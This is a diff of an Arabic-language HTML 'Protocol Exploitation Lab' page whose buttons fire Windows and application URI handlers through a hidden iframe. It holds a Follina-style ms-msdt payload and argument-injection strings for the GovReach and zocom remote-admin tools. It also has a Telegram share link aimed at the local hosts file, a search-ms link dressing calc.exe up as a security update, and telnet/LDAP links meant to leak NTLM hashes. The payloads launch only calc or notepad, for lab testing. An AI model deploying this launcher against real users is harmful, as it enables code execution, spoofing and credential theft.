@@ -1,114 +1,86 @@
 <!DOCTYPE html>
-<html lang="ar">
+<html lang="ar" dir="rtl">
 <head>
     <meta charset="UTF-8">
-    <title>Master Protocol Security Lab</title>
+    <title>Protocol Bounty Hunter Lab</title>
     <style>
-        body { font-family: 'Segoe UI', Tahoma, Geneva, Verdana, sans-serif; direction: rtl; padding: 30px; background-color: #1a1a1a; color: #e0e0e0; }
-        .category { background: #2d2d2d; padding: 20px; margin-bottom: 20px; border-radius: 10px; border-right: 5px solid #007bff; }
-        .protocol-item { background: #3d3d3d; padding: 10px; margin: 5px 0; border-radius: 5px; display: flex; justify-content: space-between; align-items: center; }
-        button { background: #28a745; color: white; border: none; padding: 8px 15px; border-radius: 4px; cursor: pointer; font-weight: bold; }
-        button:hover { background: #218838; }
-        h2 { color: #ffc107; border-bottom: 1px solid #444; padding-bottom: 10px; }
-        .danger { background: #dc3545 !important; }
-        code { color: #00ff00; background: #000; padding: 2px 4px; }
+        body { background: #0f0f0f; color: #00ff00; font-family: 'Courier New', Courier, monospace; padding: 20px; }
+        .container { max-width: 900px; margin: auto; border: 1px solid #00ff00; padding: 20px; box-shadow: 0 0 15px #00ff00; }
+        h1 { text-align: center; text-transform: uppercase; border-bottom: 2px solid #00ff00; padding-bottom: 10px; }
+        .grid { display: grid; grid-template-columns: 1fr 1fr; gap: 15px; margin-top: 20px; }
+        .card { background: #1a1a1a; border: 1px dashed #00ff00; padding: 15px; border-radius: 5px; }
+        .card h3 { margin-top: 0; color: #ff00ff; }
+        button { width: 100%; padding: 10px; background: #00ff00; color: #000; border: none; font-weight: bold; cursor: pointer; transition: 0.3s; }
+        button:hover { background: #ff00ff; color: #fff; }
+        .info { font-size: 12px; color: #888; margin-bottom: 10px; }
     </style>
 </head>
 <body>
 
-    <h1>لوحة تحكم فحص البروتوكولات (Security Audit)</h1>
-    <p>هذه الصفحة مخصصة لفحص كيف يتعامل نظام التشغيل مع طلبات البروتوكول من المتصفح.</p>
+<div class="container">
+    <h1>Protocol Exploitation Lab 2026</h1>
+    <p style="text-align: center;">جرب كل ثغرة في الـ VM وراقب الـ Event Viewer أو الـ Task Manager</p>
 
-    <div class="category">
-        <h2>1. أدوات التحكم والعمل عن بُعد (Remote Admin)</h2>
-        <div class="protocol-item">
-            <span><code>fleetdeck://</code> - FleetDeck Commander Launcher</span>
-            <button onclick="launch('fleetdeck://test --args \"whoami\"')">فحص FleetDeck</button>
+    <div class="grid">
+        
+        <div class="card">
+            <h3>🛡️ Windows Security (WdMam)</h3>
+            <p class="info">استغلال SecurityHealthHost.exe للوصول لإعدادات النظام العميقة.</p>
+            <button onclick="launch('WdMam://-ScanProgress')">فتح واجهة الحماية</button>
+            <button onclick="launch('WdMam://ms-settings:windowsdefender')" style="margin-top:5px;">توجيه لإعدادات Defender</button>
         </div>
-        <div class="protocol-item">
-            <span><code>GovReach://</code> - Goverlan Reach Console</span>
-            <button onclick="launch('GovReach://-execute notepad.exe')">فحص GovReach</button>
+
+        <div class="card">
+            <h3>🎮 Remote Admin (Goverlan/Zocom)</h3>
+            <p class="info">محاولة حقن أوامر (Argument Injection) في برامج الإدارة.</p>
+            <button onclick="launch('GovReach://-execute notepad.exe')">حقن GovReach</button>
+            <button onclick="launch('zocom://test&quot; --args &quot;calc.exe')" style="margin-top:5px;">حقن Zocom (Bypass Attempt)</button>
         </div>
-        <div class="protocol-item">
-            <span><code>zocom://</code> - 01Launcher (IIT)</span>
-            <button onclick="launch('zocom://test')">فحص Zocom</button>
+
+        <div class="card">
+            <h3>🔧 System Diagnostics (MSDT)</h3>
+            <p class="info">استغلال ثغرة Follina المعدلة لتشغيل أوامر النظام.</p>
+            <button onclick="launch('ms-msdt:/id ITW_Diagnostic /skip true /param &quot;IT_RevengePayload=calc.exe&quot;')">تشغيل MSDT Payload</button>
         </div>
+
+        <div class="card">
+            <h3>💬 Messaging (Telegram)</h3>
+            <p class="info">استغلال الروابط العميقة في تليجرام لجمع بيانات أو توجيه المستخدم.</p>
+            <button onclick="launch('tg://resolve?domain=BotFather&start=exploit_test')">فتح Telegram Bot</button>
+            <button onclick="launch('tg://share/url?url=file:///C:/Windows/System32/drivers/etc/hosts')" style="margin-top:5px;">فحص تسريب ملفات (Leak)</button>
+        </div>
+
+        <div class="card">
+            <h3>🔍 Search & Files (search-ms)</h3>
+            <p class="info">إيهام النظام بوجود ملفات خبيثة في نتائج البحث.</p>
+            <button onclick="launch('search-ms:query=Update&crumb=location:\\\\127.0.0.1\\C$\\Windows\\System32\\calc.exe&displayname=CriticalSecurityUpdate')">إظهار ملف وهمي</button>
+        </div>
+
+        <div class="card">
+            <h3>🌐 Network (Telnet/LDAP)</h3>
+            <p class="info">محاولة سحب NTLM Hashes عبر الاتصال بسيرفر خارجي.</p>
+            <button onclick="launch('telnet://127.0.0.1:445')">فتح Telnet Port 445</button>
+            <button onclick="launch('LDAP://127.0.0.1')" style="margin-top:5px;">فحص LDAP Attack</button>
+        </div>
+
     </div>
+</div>
 
-    <div class="category">
-        <h2>2. أدوات النظام والتشخيص (Windows System)</h2>
-        <div class="protocol-item">
-            <span><code>ms-msdt://</code> - Microsoft Support Diagnostic Tool</span>
-            <button class="danger" onclick="launch('ms-msdt:-id ITW_Diagnostic -skip true -param \"IT_RevengePayload=calc.exe\"')">تشغيل MSDT (Follina)</button>
-        </div>
-        <div class="protocol-item">
-            <span><code>ms-controlcenter://</code> - Windows Control Center</span>
-            <button onclick="launch('ms-controlcenter://url=C:\\Windows\\System32\\cmd.exe')">فحص Control Center</button>
-        </div>
-        <div class="protocol-item">
-            <span><code>ms-mmsys://</code> - Sound Settings (Rundll32)</span>
-            <button onclick="launch('ms-mmsys://test')">فحص MS-MMSys</button>
-        </div>
-        <div class="protocol-item">
-            <span><code>WdMam://</code> - Security Health Host</span>
-            <button onclick="launch('WdMam://test')">فحص WdMam</button>
-        </div>
-    </div>
+<script>
+    function launch(url) {
+        console.log("Attempting Launch: " + url);
+        // استخدام iframe مخفي عشان الصفحة متعملش ريفريش
+        const iframe = document.createElement('iframe');
+        iframe.style.display = 'none';
+        iframe.src = url;
+        document.body.appendChild(iframe);
+        
+        // مسح الـ iframe بعد ثانية عشان ميملاش الرام
+        setTimeout(() => {
+            document.body.removeChild(iframe);
+        }, 1000);
+    }
+</script>
 
-    <div class="category">
-        <h2>3. الاتصالات والشبكات (Terminal & Network)</h2>
-        <div class="protocol-item">
-            <span><code>telnet://</code> - Telnet Protocol Handler</span>
-            <button onclick="launch('telnet://127.0.0.1')">فتح Telnet</button>
-        </div>
-        <div class="protocol-item">
-            <span><code>rlogin://</code> - Rlogin Handler</span>
-            <button onclick="launch('rlogin://127.0.0.1')">فتح Rlogin</button>
-        </div>
-        <div class="protocol-item">
-            <span><code>LDAP://</code> - Windows Mail (WAB)</span>
-            <button onclick="launch('LDAP://127.0.0.1')">فحص LDAP</button>
-        </div>
-    </div>
-
-    <div class="category">
-        <h2>4. المراسلة والتصفح (Communication)</h2>
-        <div class="protocol-item">
-            <span><code>tg://</code> - Telegram Desktop</span>
-            <button onclick="launch('tg://resolve?domain=test')">فحص Telegram</button>
-        </div>
-        <div class="protocol-item">
-            <span><code>mailto://</code> - Thunderbird Mail</span>
-            <button onclick="launch('mailto:test@example.com?subject=test')">فحص Mailto</button>
-        </div>
-        <div class="protocol-item">
-            <span><code>microsoft-edge://</code> - MS Edge</span>
-            <button onclick="launch('microsoft-edge:http://127.0.0.1')">فتح Edge</button>
-        </div>
-    </div>
-
-    <div class="category">
-        <h2>5. البحث وإدارة الملفات (Shell)</h2>
-        <div class="protocol-item">
-            <span><code>search-ms://</code> - Windows Search</span>
-            <button onclick="launch('search-ms:query=test&displayname=SecurityUpdate')">فحص Search-MS</button>
-        </div>
-        <div class="protocol-item">
-            <span><code>calculator://</code> - Win32 Calc</span>
-            <button onclick="launch('calculator://test')">فتح الآلة الحاسبة</button>
-        </div>
-    </div>
-
-    <script>
-        function launch(url) {
-            console.log("Launching: " + url);
-            // فتح البروتوكول في نافذة مخفية عشان الصفحة متقفلش
-            let iframe = document.createElement('iframe');
-            iframe.style.display = 'none';
-            iframe.src = url;
-            document.body.appendChild(iframe);
-            setTimeout(() => document.body.removeChild(iframe), 2000);
-        }
-    </script>
 </body>
 </html>
